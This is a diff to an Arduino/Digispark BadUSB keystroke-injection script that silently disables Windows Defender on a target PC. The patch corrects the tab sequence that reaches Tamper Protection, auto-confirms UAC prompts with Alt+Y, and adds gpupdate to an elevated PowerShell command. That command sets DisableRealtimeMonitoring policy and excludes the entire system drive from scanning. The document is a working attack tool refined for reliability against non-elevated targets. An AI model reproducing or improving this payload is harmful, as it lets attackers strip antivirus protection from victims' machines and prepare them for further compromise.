@@ -5,7 +5,7 @@
  * Disable Windows Defender (persistent)
  * Flow:
  *   1. Open Windows Security straight onto Virus & threat protection settings
- *   2. Tab to the Tamper Protection toggle and switch it off
+ *   2. Tab to the Tamper Protection toggle, switch it off, confirm the UAC prompt
  *   3. Close the window
  *   4. Run ONE elevated PowerShell that
  *        - writes the Group Policy layer (DisableRealtimeMonitoring)
@@ -29,6 +29,10 @@
  *   is broken by a re-run; the policy written in step 4 persists either way, but
  *   a second run leaves TP enabled and future UI changes unprotected.
  *
+ * NOTE: switching TP off raises a UAC prompt, which is answered here with Alt+Y.
+ *   Testing this on an already-elevated shell shows no prompt at all, so do not
+ *   be misled by that -- the real target is not elevated when it gets here.
+ *
  * Flash with the Arduino IDE + Digistump AVR boards package (16.5 MHz).
  */
 
@@ -42,15 +46,25 @@
  * Strings live in flash so they don't eat the ATtiny85's 512 B of RAM.
  *
  * MSG_URI opens the settings page directly -- far steadier than searching from
- * the Start menu. On that freshly loaded page the tab order is fixed:
- *   Tab 1 = Real-time protection ... Tab 8 = Tamper Protection
- * so 8 tabs always lands on the right toggle.
+ * the Start menu. When the page loads, focus already sits on the FIRST control,
+ * Real-time protection, so the tab order from there is:
+ *   Tab 1 = Dev Drive protection      Tab 4 = Cloud-delivered protection
+ *   Tab 2 = See volumes               Tab 5 = Automatic sample submission
+ *   Tab 3 = Learn more                Tab 6 = Submit a sample manually
+ *                                     Tab 7 = Tamper Protection
+ *   Tab 8 = the "Learn more" link under Tamper Protection
+ * Seven tabs lands on the toggle; eight overshoots onto that link, which is the
+ * bug the first version had.
  *
  * MSG_RUN is typed into the Run dialog and fired with Ctrl+Shift+Enter, so it
  * starts elevated in one go. Nothing is typed into a console, so it does not
  * matter which window Windows gives focus back to after the UAC prompt.
  *
  * Two deliberate details in it:
+ *   - `gpupdate /force` is REQUIRED. Writing DisableRealtimeMonitoring to the
+ *     registry only stores the value; the Defender engine keeps running with
+ *     real-time protection on until policy is actually re-applied. Without this
+ *     the run ends with policy=True but RealTimeProtectionEnabled=True.
  *   - the registry is written with `reg add` on a string built from $p. The
  *     policy key is held by the Defender service, so CreateSubKey() throws
  *     "access denied" on the parent and New-Item aborts the rest of the line.
@@ -63,6 +77,7 @@ const char MSG_RUN[] PROGMEM =
   "$p='HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender';"
   "reg add ($p+'\\Real-Time Protection') "
   "/v DisableRealtimeMonitoring /t REG_DWORD /d 1 /f;"
+  "gpupdate /force;"
   "Add-MpPreference -ExclusionPath ($env:SystemDrive+'\\');"
   "exit\"";
 
@@ -87,16 +102,23 @@ void setup() {
   typeProgmem(MSG_URI);
   DigiKeyboard.delay(400);
   DigiKeyboard.sendKeyStroke(KEY_ENTER);
-  DigiKeyboard.delay(7000);                                 /* let the page render */
+  DigiKeyboard.delay(3500);                                 /* let the page render */
 
-  /* ---- Tab 8 = Tamper Protection, then switch it off ---- */
-  for (uint8_t i = 0; i < 8; i++) {
+  /* ---- Tab 7 = Tamper Protection, then switch it off ---- */
+  for (uint8_t i = 0; i < 7; i++) {
     DigiKeyboard.sendKeyStroke(KEY_TAB);
     DigiKeyboard.delay(250);
   }
   DigiKeyboard.delay(400);
-  DigiKeyboard.sendKeyStroke(KEY_SPACE);                    /* no dialog, applies at once */
-  DigiKeyboard.delay(3000);
+  DigiKeyboard.sendKeyStroke(KEY_SPACE);
+  /*
+   * Switching TP off raises a UAC prompt. Answering with Alt+Y keeps focus in
+   * the Security window, so no extra click is needed afterwards. Elevation
+   * itself takes a moment, so wait before carrying on.
+   */
+  DigiKeyboard.delay(1500);
+  DigiKeyboard.sendKeyStroke(KEY_Y, MOD_ALT_LEFT);          /* ALT Y = Yes */
+  DigiKeyboard.delay(2500);
 
   /* ---- Close Windows Security ---- */
   DigiKeyboard.sendKeyStroke(KEY_F4, MOD_ALT_LEFT);         /* ALT F4 */
@@ -110,7 +132,7 @@ void setup() {
   DigiKeyboard.sendKeyStroke(KEY_ENTER, MOD_CONTROL_LEFT | MOD_SHIFT_LEFT);
   DigiKeyboard.delay(2500);
   DigiKeyboard.sendKeyStroke(KEY_Y, MOD_ALT_LEFT);          /* ALT Y = Yes */
-  DigiKeyboard.delay(4000);                                 /* let it run */
+  DigiKeyboard.delay(9000);                                 /* reg add + gpupdate + exclusion */
 
   digitalWrite(LED_PIN, LOW);
 }
